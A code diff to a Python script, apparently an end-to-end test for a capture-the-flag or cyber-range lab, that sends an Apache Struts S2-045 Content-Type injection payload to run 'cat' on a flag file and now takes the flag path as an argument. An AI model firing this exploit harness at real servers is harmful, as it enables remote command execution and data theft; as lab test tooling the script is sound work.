@@ -37,8 +37,8 @@ S2_045_PAYLOAD = (
 _FLAG = re.compile(r"\b[0-9a-fA-F]{64}\b")
 
 
-def fetch_flag(host: str, port: int, timeout: float, path: str = "/") -> str:
-    payload = S2_045_PAYLOAD.replace("__CMD__", "cat /flag")
+def fetch_flag(host: str, port: int, timeout: float, path: str = "/", flag_path: str = "/flag") -> str:
+    payload = S2_045_PAYLOAD.replace("__CMD__", f"cat {flag_path}")
     conn = http.client.HTTPConnection(host, port, timeout=timeout)
     try:
         conn.request("GET", path, headers={"Content-Type": payload, "User-Agent": "cyberfield-e2e"})
@@ -78,8 +78,9 @@ def main(argv: list[str]) -> int:
     port = int(argv[2])
     timeout = float(argv[3]) if len(argv) > 3 else 30.0
     path = argv[4] if len(argv) > 4 else "/"
+    flag_path = argv[5] if len(argv) > 5 else "/flag"
     try:
-        print(fetch_flag(host, port, timeout, path))
+        print(fetch_flag(host, port, timeout, path, flag_path))
     except Exception as exc:  # noqa: BLE001 - a failure is a non-zero exit, not a crash
         print(str(exc), file=sys.stderr)
         return 1
